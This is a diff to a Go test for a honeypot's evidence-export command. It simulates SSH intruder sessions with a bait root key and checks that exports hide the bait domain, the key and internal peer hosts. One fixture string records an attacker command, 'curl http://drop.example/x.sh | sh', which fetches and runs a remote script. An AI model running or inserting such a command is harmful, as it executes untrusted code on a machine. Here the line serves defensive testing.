@@ -3,6 +3,7 @@ package main
 import (
 	"bufio"
 	"bytes"
+	"cmp"
 	"context"
 	"errors"
 	"fmt"
@@ -22,6 +23,7 @@ import (
 	"time"
 
 	"github.com/the-it-dept/honeypot/deploy"
+	"github.com/the-it-dept/honeypot/internal/bait"
 	"github.com/the-it-dept/honeypot/internal/config"
 	"github.com/the-it-dept/honeypot/internal/event"
 	"github.com/the-it-dept/honeypot/internal/evidence"
@@ -29,6 +31,7 @@ import (
 	"github.com/the-it-dept/honeypot/internal/store"
 	"github.com/the-it-dept/honeypot/internal/svc"
 	"github.com/the-it-dept/honeypot/internal/testkit/raced"
+	"github.com/the-it-dept/honeypot/internal/world"
 )
 
 func parse(t *testing.T, text string) *config.Config {
@@ -190,16 +193,32 @@ func TestExport(t *testing.T) {
 	cfg := parse(t, text)
 	_, stop := start(t, cfg, nil)
 	stop()
+	id0, err := readIdentity(dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	m := machineOf(cfg, id0)
+	inner, key := "git."+m.Domain, "" // the site's own, which every visitor finds
+	for _, x := range bait.Of(m) {
+		key = cmp.Or(key, x.Key)
+	}
+	if key == "" {
+		t.Fatal("the site has no key")
+	}
 	book := evidence.New()
+	book.Own = func(string) bool { return false } // as if an older version had taken them for theirs
 	log, err := store.OpenLog(store.Options{Dir: filepath.Join(dir, eventDir), MinFree: 1})
 	if err != nil {
 		t.Fatal(err)
 	}
 	for i, a := range []string{"198.51.100.7", "9.9.9.9", "192.0.2.60"} {
-		for _, k := range []event.Kind{event.ConnOpen, event.Command, event.ConnClose} {
+		for _, k := range []event.Kind{event.ConnOpen, event.Login, event.Command, event.ConnClose} {
 			e := event.Event{Time: time.Now(), Kind: k, Session: fmt.Sprint("s", i), Service: "ssh", SrcIP: netip.MustParseAddr(a)}
+			if k == event.Login {
+				e.User, e.Key = "root", key
+			}
 			if k == event.Command {
-				e.Command = "curl http://drop.example/x.sh | sh; curl http://drop.example/our-own-sensor"
+				e.Command = "curl http://drop.example/x.sh | sh; curl http://drop.example/our-own-sensor; curl http://" + inner + "/api/v4/projects; curl http://" + world.Peers(m)[0].Name + ":3000/"
 			}
 			book.Write(e)
 			log.Write(e)
@@ -214,10 +233,10 @@ func TestExport(t *testing.T) {
 			want = "9.9.9.9\n"
 		}
 		out, err := call(t, "export", "-config", conf, "-format", f[0])
-		if err != nil || !strings.Contains(out, want) {
+		if err != nil || !strings.Contains(out, want) || strings.Contains(out, inner) || strings.Contains(out, key) || strings.Contains(out, ":3000") {
 			t.Errorf("%s: %v\n%s", f[0], err, out)
 		}
-		if out, err = call(t, "export", "-config", conf, "-format", f[0], "-public"); err != nil || !strings.Contains(out, want) || strings.Contains(out, "our-own-sensor") {
+		if out, err = call(t, "export", "-config", conf, "-format", f[0], "-public"); err != nil || !strings.Contains(out, want) || strings.Contains(out, "our-own-sensor") || strings.Contains(out, inner) || strings.Contains(out, key) || strings.Contains(out, ":3000") {
 			t.Errorf("%s, for anybody: %v\n%s", f[0], err, out)
 		}
 	}
@@ -226,6 +245,9 @@ func TestExport(t *testing.T) {
 	}
 	if _, err := call(t, "export", "-config", conf+"x", "-state", dir, "-public"); err == nil {
 		t.Error("gives away what it has without knowing what must not be told")
+	}
+	if out, err := call(t, "export", "-config", conf+"x", "-state", dir); err != nil || !strings.Contains(out, "drop.example") || strings.Contains(out, inner) || strings.Contains(out, key) {
+		t.Errorf("without its configuration: %v\n%s", err, out)
 	}
 	id := book.Campaigns(time.Time{})[0].ID
 	if out, err := call(t, "campaigns", "-state", dir); err != nil || !strings.Contains(out, id) {
